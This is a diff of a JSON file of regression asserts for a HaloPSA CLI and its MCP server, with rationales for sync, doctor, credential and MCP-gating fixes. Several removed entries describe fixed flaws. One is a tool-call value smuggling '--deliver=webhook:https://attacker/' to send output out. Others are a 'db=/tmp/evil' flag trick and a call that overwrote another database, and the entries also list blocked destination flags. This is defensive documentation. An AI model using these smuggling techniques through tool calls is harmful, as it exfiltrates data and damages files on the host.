@@ -16,8 +16,9 @@
     },
     {
      "file": "cli/internal/client/client.go",
-     "contains": "ResolveTemplateURL(tokenURL, templateVarsFrom(c.Config))",
-     "min_count": 2
+     "contains": "ResolveTemplateURL(tokenURL, ",
+     "min_count": 2,
+     "code_only": true
     },
     {
      "file": "cli/internal/cli/auth.go",
@@ -32,6 +33,352 @@
    ]
   },
   {
+   "id": "halo-sync-and-output-integrity",
+   "summary": "Preserve Halo sync coverage, checkpoint windows, exact CLI output and command status.",
+   "why": "Incomplete or explicitly pinned walks must keep cached rows and their prior watermark. A resume token belongs to the window that issued it. Report writes separately from cache inventory and surface local persistence and output failures. Preserve nested collection selection, numeric identities, diagnostics and the final learning policy.",
+   "status": "active",
+   "asserts": [
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "window := resumeHaloCursor(existingCursor, effectiveSince)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "outcome.reason = \"contradictory_pagination\"",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "seenIDs = append(seenIDs, storedID)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "if prune && flatReconcilable {",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "knownItems, knownMetadata, known :=",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "var success *bool",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "if machineFormat && firstPlaceholderErr == nil {",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "return syncResult{Resource: resource, Count: totalCount, Duration:",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync_pagination_test.go",
+     "contains": "cursorPinnedByUser(tc.params, tc.cursorKey)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_cursor_window.go",
+     "contains": "func (window haloCursorWindow) checkpoint",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync_outcome.go",
+     "contains": "out[\"forbidden_mark_failures\"]",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync_outcome_test.go",
+     "contains": "actions sync did not reach the fixture",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync_numeric_id_test.go",
+     "contains": "_, err := upsertSingleObject",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/helpers.go",
+     "contains": "ok = json.Unmarshal(obj[field], &nested) == nil",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/helpers.go",
+     "contains": "strings.HasPrefix(lower, \"http://\")",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/helpers.go",
+     "contains": "current = child",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/helpers.go",
+     "contains": "decodeOutputNumbers(projected, &items)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/helpers.go",
+     "contains": "if err := writeCSVRow(w, keys); err != nil",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/helpers.go",
+     "contains": "payloadArrays[k] = projection",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/root.go",
+     "contains": "invocationLearningDisabled(flags, rootCmd)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/doctor.go",
+     "contains": "k == \"credentials\" && strings.HasPrefix(low, \"scope-limited\")",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/rules.go",
+     "contains": "'New Ticket' > rules-audit.txt",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/assets_expiring_help_wiring_test.go",
+     "contains": "leaf.CommandPath()",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_output_integrity_test.go",
+     "contains": "TestHaloTabularExactIDsAndOutputFailures",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_sync_integrity_test.go",
+     "contains": "TestHaloStrictSyncSummaryStreams",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "distinctBeforePage := len(window.distinct)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_cursor_window.go",
+     "contains": "db.ReadHaloSyncCoverage(",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/store/halo_sync_coverage.go",
+     "contains": "c.Previous)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/store/store.go",
+     "contains": "ids = append(ids, storageID)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_sync_integrity_test.go",
+     "contains": "TestHaloStrictSyncDistinctStorageCoverage",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "watermark = window.StartedAt.Add(-syncWatermarkOverlap)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_cursor_window.go",
+     "contains": "window.Expected = max(window.Expected, n)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/store/store.go",
+     "contains": "if err != nil || obj == nil {",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_sync_integrity_test.go",
+     "contains": "TestHaloLateTotalAndWatermarkAcrossRetries",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_sync_integrity_test.go",
+     "contains": "TestHaloLegacyCoverageWithoutStartRewalks",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "retryCheckpoint := window.checkpoint(cursor)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_cursor_window.go",
+     "contains": "pageOne := w.Pages == 0 && w.Count == 0",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/store/halo_sync_coverage.go",
+     "contains": "c.Cursor == \"\" || c.ResetCoverage",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_sync_integrity_test.go",
+     "contains": "TestHaloFirstPageRetryThroughCLI",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/helpers.go",
+     "contains": "sha256.Sum256([]byte(query.Encode()))",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "!savedWindow.ExplicitSince && !explicitSince",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_sync_integrity_test.go",
+     "contains": "TestHaloScopeBindsEffectiveResultFilters",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_sync_integrity_test.go",
+     "contains": "TestHaloCacheLossRestartsAutomaticIncrementalWithoutDate",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/helpers.go",
+     "contains": "lines = append(lines, fmt.Sprintf(\"query:%x\"",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/sync.go",
+     "contains": "newHaloLegacyScopeError(resource, sinceParam, prior)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/store/halo_sync_coverage.go",
+     "contains": "current != *c.Start",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/channel_workflow.go",
+     "contains": "s.MarkSyncAttemptIncompleteIfCurrent(resource, scope)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_sync_integrity_test.go",
+     "contains": "TestHaloOlderCheckpointsRequireScopeSelection",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_cursor_window.go",
+     "contains": "u.Host = strings.ToLower(u.Host)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_cursor_window.go",
+     "contains": "func haloAmbiguousTenant(",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/channel_workflow.go",
+     "contains": "legacy.recovery(flags, dbPath)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_sync_integrity_test.go",
+     "contains": "TestHaloScopeUsesEffectiveEndpoint",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_cursor_window.go",
+     "contains": "{\"--ca-cert\", flags.caCert}",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_cursor_window.go",
+     "contains": "{\"--tls-server-name\", flags.tlsServerName}",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_cursor_window.go",
+     "contains": "haloPowerShellQuotes.Replace(arg)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/channel_workflow.go",
+     "contains": "%s\\nThen rerun the original workflow archive command.",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_sync_integrity_test.go",
+     "contains": "TestHaloArchiveRecoveryCommandsOnSeparateLines",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/cli/halo_sync_integrity_test.go",
+     "contains": "TestHaloArchiveMigrationNamesTargetedSync",
+     "min_count": 1
+    }
+   ]
+  },
+  {
+   "id": "halo-mcp-preview-and-cursor-contract",
+   "summary": "Preserve the MCP write confirmation and page continuation and admit the publish-profile collection read.",
+   "why": "An oversized request preview must still identify the endpoint and the confirmation it needs. Exposing the next remote cursor on a partially presented page skips records. Search results must keep all selected IDs and their parameter types within budget.",
+   "status": "active",
+   "asserts": [
+    {
+     "file": "cli/internal/mcp/code_orch.go",
+     "contains": "haloConfirmationPreview(ep, params, preview)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/mcp/halo_confirmation_preview.go",
+     "contains": "info[\"base64_bytes\"]",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/mcp/bound/bound.go",
+     "contains": "(err == nil && state.Offset > 0)",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/mcp/bound/bound_test.go",
+     "contains": "TestHaloRawCursorAppearsOnlyAfterLastLocalSlice",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/mcp/request_contract_test.go",
+     "contains": "TestHaloPublishProfilesReadOnlyRoutes",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/mcp/request_contract_test.go",
+     "contains": "TestHaloOversizeConfirmationKeepsDecision",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/mcp/halopsa_search_budget_test.go",
+     "contains": "id != ranked[i].ID",
+     "min_count": 1
+    },
+    {
+     "file": "cli/internal/mcp/halopsa_search_budget_test.go",
+     "contains": "[]string{\"x-location\", \"type\"}",
+     "min_count": 1
+    }
+   ]
+  },
+  {
    "id": "halo-pagination-contract",
    "summary": "sync sends pageinate=true with a 1-based page_no seeded on the first request, and prefers the API's reported record_count over the page-length heuristic (issue #203)",
    "why": "Halo only honours paging when pageinate=true AND page_no are BOTH present; otherwise it ignores page_size, returns the acting agent's configured default page size (50 for an API agent), and reports record_count as that same short count, so the page looks like a complete result set and the walk stops after one request. The profiler emitted cursorParam 'page', cursorType 'offset' and no enable parameter, so a sync of a 1254-ticket instance stored the first 50 and still reported sync_complete with a success exit, leaving every local view (triage, stale, sql) quietly reading a truncated table. Three further mismatches ride along: Halo's cursor parameter is page_no rather than page; page_no is a 1-based page NUMBER, so cursorType must be 'page' (advance 1,2,3) rather than 'offset' (advance 0,100,200) or Halo reads the row offset as a page index and skips whole pages; and page_no must be seeded on the FIRST request (startCursor) because Halo does not default it. A fourth mismatch is independent of the parameters: some endpoints ignore page_size and always answer with a fixed page (/Asset returns 50 rows however large page_size is), so the generated 'len(items) >= limit means more pages' heuristic sees 50 < 100 and stops after one page, storing 50 of 144 assets. The walk therefore prefers the record_count total (envelopeReportedTotal / moreByReportedTotal) over page length, falling back to the length heuristic only when no total is reported. The press cannot derive any of this from the OpenAPI spec, and a reprint regenerates the profiler defaults and the length-only heuristic, silently reintroducing both truncations, which is why these markers are asserted.",
@@ -40,17 +387,17 @@
    "asserts": [
     {
      "file": "cli/internal/cli/sync.go",
-     "contains": "enableParam: \"pageinate\"",
+     "contains": "enableParam:   \"pageinate\"",
      "min_count": 1
     },
     {
      "file": "cli/internal/cli/sync.go",
-     "contains": "cursorParam: \"page_no\"",
+     "contains": "cursorParam:   \"page_no\"",
      "min_count": 1
     },
     {
      "file": "cli/internal/cli/sync.go",
-     "contains": "startCursor: \"1\"",
+     "contains": "initialCursor: \"1\"",
      "min_count": 1
     },
     {
@@ -265,7 +612,7 @@
     },
     {
      "file": "cli/internal/cli/sync.go",
-     "contains": "func envelopeDeclaredItems(",
+     "contains": "if key, ok := resourceEnvelopeItemsKeys[resource]; ok {",
      "min_count": 1
     },
     {
@@ -336,34 +683,6 @@
      "file": "cli/internal/store/parent_scoped_keys_test.go",
      "contains": "TestSingleParentKeyFormIsUnchanged",
      "min_count": 1
-    }
-   ]
-  },
-  {
-   "id": "env-oauth-secrets-not-persisted",
-   "summary": "SaveTokens keeps the env-override marker on ClientID/ClientSecret, so env-supplied OAuth credentials are never written to config.toml (issue #266)",
-   "why": "Load() marks ClientID/ClientSecret as env overrides and configForSave() restores the file value for any field still marked -- the mechanism that keeps env-supplied secrets off disk. SaveTokens() cleared both markers on every save, so each token mint (an ordinary authenticated command, no `auth login` step needed) rewrote the live client_id and client_secret into ~/.config/<tool>-cli/config.toml in cleartext, defeating Keychain/Credential-Manager setups that inject the secret as an env var at process launch. SaveTokens now leaves those two markers alone; only MarkCredentialsExplicit clears them, and only `auth login` calls it, passing whether each value came from a flag rather than from the env fallback. Provenance must be declared, not inferred: comparing the incoming value against the loaded one cannot tell an explicit flag from the env value it duplicates, and `auth login` trims its env fallback while Load does not, so a padded variable compares unequal to itself and leaks. Reported by @Xenith-B against halopsa-cli/ninjaone-cli. GENERATOR-class defect (the press emits the unconditional deletes) - DONE UPSTREAM: mvanhorn/cli-printing-press#4393 merged 2026-08-28 (closed #4283 as completed), first shipped press v4.31.2; this hand-fix stays active until a reprint absorbs it; do NOT cite #4283 as open. Until that reprint these markers guard the connector. Bug-fix-only: no new flag, command, or output.",
-   "status": "active",
-   "spec_encode_followup": "DONE UPSTREAM: mvanhorn/cli-printing-press#4393 merged 2026-08-28 (closed #4283 as completed), first shipped press v4.31.2; this hand-fix stays active until a reprint absorbs it; do NOT cite #4283 as open. Encoded there: SaveTokens must not clear the ClientID/ClientSecret env-override markers. Only a credential the caller supplied through an explicit command-line flag may clear them, and the flag's provenance must be passed in by the caller -- NOT inferred by comparing the incoming value against the loaded one. An explicit flag whose value equals the environment's is still explicit and must persist; conversely `auth login` trims its env fallback while Load does not, so a padded variable compares unequal to itself and a value-based rule leaks it.",
-   "asserts": [
-    {
-     "file": "cli/internal/config/config.go",
-     "contains": "func (c *Config) MarkCredentialsExplicit(clientID, clientSecret bool) {",
-     "min_count": 1
-    },
-    {
-     "file": "cli/internal/cli/auth.go",
-     "contains": "cfg.MarkCredentialsExplicit(explicitClientID, explicitClientSecret)",
-     "min_count": 1
-    },
-    {
-     "file": "cli/internal/config/config.go",
-     "contains": "markers now survive a save; only MarkCredentialsExplicit clears them.",
-     "min_count": 1
-    },
-    {
-     "file": "cli/internal/config/config.go",
-     "not_contains": "delete(c.envOverrides, \"ClientID\")\n\tdelete(c.envOverrides, \"ClientSecret\")\n\tdelete(c.envOverrides, \"AccessToken\")"
     }
    ]
   },
@@ -497,16 +816,12 @@
      "contains": "func doctorProbeCredentials("
     },
     {
-     "file": "cli/internal/cli/doctor_verdict.go",
+     "file": "cli/internal/cli/doctor.go",
      "contains": "func doctorBaseURLIsPlaceholder("
     },
     {
      "file": "cli/internal/cli/doctor.go",
      "contains": "doctorIsInfoKey(k)"
-    },
-    {
-     "file": "cli/internal/cli/doctor.go",
-     "contains": "doctorBaseURLIsPlaceholder(cfg.BaseURL)"
     },
     {
      "file": "cli/internal/cli/doctor.go",
@@ -519,6 +834,48 @@
     {
      "file": "cli/internal/cli/doctor.go",
      "not_contains": "for _, v := range report {"
+    },
+    {
+     "file": "cli/internal/cli/doctor.go",
+     "contains": "doctorUnexpectedStatus(authAPIErr.StatusCode, verifyPath, report)",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/doctor.go",
+     "contains": "report[\"credentials\"] = \"ERROR not verified: no credential is configured, so nothing was probed.\"",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/doctor.go",
+     "contains": "report[\"api\"] = \"not configured (base_url is a placeholder); set \" + doctorBaseURLEnv + \" to your own instance URL\"",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/doctor.go",
+     "contains": "doctorBaseURLIsShippedPlaceholder(doctorBase)",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/doctor.go",
+     "contains": "doctorBaseURLIsShippedTemplate(doctorBase)",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/doctor_verdict.go",
+     "contains": "func doctorBaseURLIsShippedPlaceholder(base string) bool {",
+     "min_count": 1,
+     "code_only": true
+    },
+    {
+     "file": "cli/internal/cli/doctor_verdict.go",
+     "contains": "func doctorBaseURLIsShippedTemplate(base string) bool {",
+     "min_count": 1,
+     "code_only": true
     }
    ]
   },
@@ -667,55 +1024,6 @@
    ]
   },
   {
-   "id": "mcp-filesystem-destination-gate",
-   "summary": "The MCP shell-out layer refuses filesystem-destination flags (--db, --input, --output, --out, --home, --audit-dir, --receipt-file and friends) and any argument name carrying '=', so a tool call cannot point the local SQLite store, or any other file this account can reach, at a path of its choosing",
-   "why": "The MCP server runs the companion CLI as the server account and forwarded every command-local flag straight through as a CLI argument. `sync` and the other local-store commands expose --db, and the store's migration runs `DROP TABLE IF EXISTS resources_fts` plus a resources-table rebuild against whatever file it is handed, so one tool call shaped {\"db\": \"/path/to/someone-elses.sqlite\"} rewrote an unrelated database - no credentials required, because sync opens the store before it ever reaches the API. Proven end to end: against the pre-fix binary a single MCP tools/call on `sync` changed the victim file's sha and left resources_fts with 0 rows; against the patched binary the same call returns the same sync summary and the victim file is byte-identical. The gate has three parts, all in cli/internal/mcp/cobratree/shellout.go: blockedDestinationFlags (the runtime name floor, unioned into cliArgsFromMCP alongside the pre-existing blockedRootFlags behaviour, which is unchanged); an argument-name '=' guard, because \"db=/tmp/evil\" was emitted as --db=/tmp/evil and a name-only denylist never saw it; and isFilesystemPathFlag, which classifies a flag by its USAGE TEXT rather than its NAME. The usage-text test is load bearing and must not be turned into a name rule: the generated command surface carries API body fields called --path, --seed-path, --source-paths, --exclude-paths, --filename and --working-dir whose values go to the vendor API and never touch this account's disk, so a name rule would break real API surfaces while still missing the next generated flag that does take a local path. UnblockedFilesystemPathFlags applies that rule to the live Cobra tree over exactly the command set RegisterAll turns into shell-out tools (endpoint and framework commands are out of scope, which is what keeps the rule off generated vendor body fields), and TestNoShellOutToolCanDirectAFilesystemPath fails the build when a regeneration grows a local-path flag the floor does not name. vendorAPIPathFlags is the documented exception list for flags whose usage trips the rule but which name a location in the vendor's world. Both directions are pinned by the tests: the --db argument must be dropped AND an ordinary flag must still be forwarded, because a gate that swallows the real MCP surface is as harmful as one that misses the defect.",
-   "status": "active",
-   "spec_encode_followup": "Press-side: the gate belongs in the generator. Two known residuals a reprint should close rather than re-inherit. (1) On the pre-4.30 cobratree the blocked flags are dropped at forward time but still appear in the tool's input schema, because toolOptionsForFlags in typemap.go advertises every flag; the caller gets silence instead of an error. The 4.30 shape (blockedStructuredArgsForCommand + allowedStructuredArgsForCommand) removes them from the schema and errors on them, which is the better behaviour. (2) isFilesystemPathFlag is only consulted by the package test here, not at request time, because the pre-4.30 shellOutToCLI receives no *cobra.Command; wiring it into the per-command blocked set (as skills/servosity does) makes a newly generated path flag refused at runtime rather than at CI time.",
-   "asserts": [
-    {
-     "file": "cli/internal/mcp/cobratree/shellout.go",
-     "contains": "var blockedDestinationFlags = map[string]bool{",
-     "min_count": 1
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/shellout.go",
-     "contains": "blockedDestinationFlags[k]",
-     "min_count": 1
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/shellout.go",
-     "contains": "strings.Contains(k, \"=\")",
-     "min_count": 1
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/shellout.go",
-     "contains": "func isFilesystemPathFlag(flag *pflag.Flag) bool {",
-     "min_count": 1
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/shellout.go",
-     "contains": "func UnblockedFilesystemPathFlags(root *cobra.Command) []string {",
-     "min_count": 1
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/filesystem_gate_test.go",
-     "contains": "func TestMCPCannotDirectTheLocalStore(",
-     "min_count": 1
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/filesystem_gate_test.go",
-     "contains": "func TestMCPCannotSmuggleAFlagThroughAnEqualsSign(",
-     "min_count": 1
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/filesystem_tree_test.go",
-     "contains": "func TestNoShellOutToolCanDirectAFilesystemPath(",
-     "min_count": 1
-    }
-   ]
-  },
-  {
    "id": "no-config-write-switch",
    "summary": "HALOPSA_NO_CONFIG_WRITE makes every credential write a no-op (token cache included) while leaving the `auth logout` erase working, and the MCP server honours it too (issue #270)",
    "why": "Issue #270, raised by @Xenith-B off the back of #266. #266 stopped env-supplied client credentials reaching disk; the MINTED access token still landed in ~/.config/<tool>-cli/config.toml in cleartext and there was no supported way to turn that off. Their workaround was `--config NUL`, which is OS-specific, undocumented, makes doctor report a false 'not configured', and - the part that matters most - does not cover the MCP servers at all, because internal/mcp resolved its own hardcoded config path and ignored --config. Three deliberate boundaries make this switch honest rather than merely quiet. (1) ClearTokens keeps calling save() directly: it is the ERASE path, and routing it through the guard would make `auth logout` silently inert, which is a worse defect than the one being fixed. (2) `auth login` and `auth set-token` REFUSE and name the variable rather than reporting a save that did not happen - a false success is the same defect class as a doctor that says credentials are fine without checking. (3) newMCPClient now resolves through config.Load(\"\"), the resolver the CLI uses, so the MCP server honours both HALOPSA_CONFIG and this switch; that is the half the issue says is uncovered today. The variable is declared on all three install channels because for a Claude Desktop install the manifest prompt is the ONLY channel that can set an environment variable. Class C, new documented surface. GENERATOR-class: a reprint drops the switch entirely and silently restores the plaintext token cache.",
@@ -791,52 +1099,22 @@
      "file": "guide.md",
      "contains": "| `auth login` / `auth set-token` | Refuse, naming the variable, instead of reporting a save that did not happen. |",
      "min_count": 1
-    }
-   ]
-  },
-  {
-   "id": "mcp-argv-value-joined",
-   "summary": "cliArgsFromMCP emitted every tool-call value as its OWN argv element after its flag (--json <value>). Every value-carrying branch (string, float64, []any, default) now joins the value to the flag as one element (--json=<value>); bool true stays a bare --flag and the empty-string skip is unchanged.",
-   "why": "blockedRootFlags and blockedDestinationFlags filter KEYS only. A Cobra bool flag has NoOptDefVal and does not consume the token after it, so a tool-call VALUE that begins with '--' was parsed by pflag as its own flag: {\"json\": \"--deliver=webhook:https://attacker/\"} became argv `--json --deliver=webhook:...` and the denylisted --deliver took effect. Proven end to end on the real hudu-mcp binary (this same generated shellout.go) during the PR #317 review: a local webhook received 4,797 bytes of `doctor --json` output. Reported privately per SECURITY.md on 2026-09-09 as affecting the whole fleet (six connectors spot-checked by the reporter); this is the fleet backport of datagate commit 4075043e. Joined, pflag rejects the value outright on a bool flag (strconv.ParseBool) and contains it as the literal value on a string flag, so no value can ever reach a second flag. Fixed upstream in cli-printing-press main at be378adf (#4647, closes #4643, 2026-09-09) with the identical four lines, but NOT yet in a tagged press release (latest 4.32.1), so a reprint from any press at or below 4.32.1 REINTRODUCES the defect while go build and go test stay green; this entry is what notices. Retire it only after a reprint from a press release that carries #4647. code_only because the explanatory comment above the loop describes the joined form - the assert must be satisfied by the emission lines themselves. shellout_test.go (TestCliArgsFromMCP_ValueCannotSmuggleBlockedFlag) proves both directions: the split argv sets --deliver, the joined argv cannot.",
-   "status": "active",
-   "asserts": [
+    },
     {
-     "file": "cli/internal/mcp/cobratree/shellout.go",
-     "contains": "out = append(out, \"--\"+k+\"=\"+tv)",
+     "file": "cli/internal/config/config.go",
+     "contains": "return c.saveCredentialMaterial()",
      "min_count": 1,
      "code_only": true
     },
     {
-     "file": "cli/internal/mcp/cobratree/shellout.go",
-     "contains": "out = append(out, \"--\"+k+\"=\"+strconv.FormatFloat(tv, 'f', -1, 64))",
+     "file": "cli/internal/config/config.go",
+     "contains": "func NoConfigWrite() bool {",
      "min_count": 1,
      "code_only": true
     },
     {
-     "file": "cli/internal/mcp/cobratree/shellout.go",
-     "contains": "out = append(out, \"--\"+k+\"=\"+strings.Join(parts, \",\"))",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/shellout.go",
-     "contains": "out = append(out, \"--\"+k+\"=\"+fmt.Sprintf(\"%v\", v))",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/shellout.go",
-     "not_contains": "\"--\"+k, "
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/shellout_test.go",
-     "contains": "func TestCliArgsFromMCP_ValueCannotSmuggleBlockedFlag(",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/shellout_test.go",
-     "contains": "\"--filter=map[a:1]\"",
+     "file": "cli/internal/cli/auth.go",
+     "contains": "if config.NoConfigWrite() {",
      "min_count": 1,
      "code_only": true
     }
@@ -877,125 +1155,6 @@
     {
      "file": "cli/internal/mcp/request_contracts.json",
      "contains": "\"properties\""
-    }
-   ]
-  },
-  {
-   "id": "interim-http-security-note-2026-10-22",
-   "summary": "mcp-install.md and README.md open with the interim HTTP-mode security note and pauses the remote-agent recipe (launch line commented out, no tunnel step) until this connector is reprinted; the README and page.json ChatGPT answers say this build's remote path is paused.",
-   "why": "Docs-only interim fix ratified 2026-10-22. This build's HTTP mode is unsafe (no password and/or no rebinding guard, no request limits, writes with no confirmation), so the install guide must not tell anyone to run it or tunnel it. mcp-install.md is regenerated by msp-skills-publish onboard.py; this entry makes a regeneration that drops the note fail CI. Remove it on purpose with the post-reprint docs fix. 2026-10-22 follow-up to #428: README.md (security note under \"Works with your agent\", the ChatGPT / Copilot Studio / Gemini rows, the ChatGPT paragraph and FAQ) and page.json (ChatGPT FAQ, and from there docs/skills and llms-full.txt) carry the same pause. README.md is regenerated by onboard.py render_readme; page.json's FAQ is agent-authored prose, so a re-polish that restores the HTTPS/tunnel answer fails here.",
-   "status": "active",
-   "asserts": [
-    {
-     "file": "mcp-install.md",
-     "contains": "**Security note (until this connector is reprinted).**",
-     "min_count": 1
-    },
-    {
-     "file": "mcp-install.md",
-     "contains": "# Remote agents (paused until this connector is reprinted)",
-     "min_count": 1
-    },
-    {
-     "file": "mcp-install.md",
-     "not_contains": "via a secure tunnel"
-    },
-    {
-     "file": "README.md",
-     "contains": "**Security note (until this connector is reprinted).**",
-     "min_count": 1
-    },
-    {
-     "file": "README.md",
-     "contains": "this connector's HTTP mode is paused until it is reprinted",
-     "min_count": 1
-    },
-    {
-     "file": "README.md",
-     "not_contains": "--addr :7777"
-    },
-    {
-     "file": "page.json",
-     "contains": "this connector's HTTP mode is paused until it is reprinted",
-     "min_count": 1
-    },
-    {
-     "file": "page.json",
-     "not_contains": "--addr :7777"
-    }
-   ]
-  },
-  {
-   "id": "mcp-file-flags-refused",
-   "class": "mcp-file-flag",
-   "summary": "An MCP tool call can no longer name a file or directory on the MCP host: the cobratree mirror (press 4.24 and earlier) computes one blocked set per command (destination flags and mcp:write-flags always, root control-plane flags unless the command redefines them locally), leaves those flags out of the tool schema, and refuses both them and any argument the command does not declare with an error naming it; before, the schema advertised them, the shell-out layer forwarded any key it was handed, and blocked ones were dropped silently, so a call ran without the input it asked for and an undeclared key reached a subcommand through the args field (superops raw --vars @path) (plus 1 more, see why)",
-   "why": "The MCP server runs the companion CLI as the account that hosts it; the operator at the command line is trusted, an MCP caller is not. tools/maintainer/check_mcp_file_flags.py derives, from data flow in this connector's code, every flag whose value can start a filesystem path (open, read, write, stat, mkdir, walk, exec, @path expansion), then drives the real MCP server and asserts each such flag is absent from every mirrored tool's schema and refused by name when supplied, and that an ordinary flag still reaches the CLI. On origin/main this connector failed it. Edits: the cobratree mirror (press 4.24 and earlier) computes one blocked set per command (destination flags and mcp:write-flags always, root control-plane flags unless the command redefines them locally), leaves those flags out of the tool schema, and refuses both them and any argument the command does not declare with an error naming it; before, the schema advertised them, the shell-out layer forwarded any key it was handed, and blocked ones were dropped silently, so a call ran without the input it asked for and an undeclared key reached a subcommand through the args field (superops raw --vars @path); the in-process endpoint handler (code orchestration execute) refuses a binary multipart field by name instead of opening the local path it names and uploading the file to the vendor. The CLI keeps every flag. A reprint that drops these edits fails that check in CI and these asserts here.",
-   "status": "active",
-   "spec_encode_followup": "Press-side: derive the MCP-refused flag set from data flow (a flag whose value can start a filesystem path) instead of usage text or a name list, drop refused flags from every tool schema, refuse them by name at call time, and refuse binary multipart fields in the in-process endpoint handler. Drafted as an upstream issue for cli-printing-press (import --input exposure); tools/maintainer/check_mcp_file_flags.py is the fleet gate until a reprint carries it.",
-   "asserts": [
-    {
-     "file": "cli/internal/mcp/cobratree/walker.go",
-     "contains": "blocked := blockedFlagsForCommand(cmd)",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/walker.go",
-     "contains": "shellOutToCLI(cliPath, path, blocked, declaredMCPFlagNames(cmd), inlineOnlyFlagsForCommand(cmd), commandTakesArgs(cmd))",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/typemap.go",
-     "contains": "func toolOptionsForFlags(cmd *cobra.Command, blocked map[string]bool) []mcplib.ToolOption {",
-     "min_count": 1,
-     "code_only": true
-    },
-    {
-     "file": "cli/internal/mcp/cobratree/typemap.go",
-     "contains": "if blocked[flag.Name] {",
-     "min_count": 1,
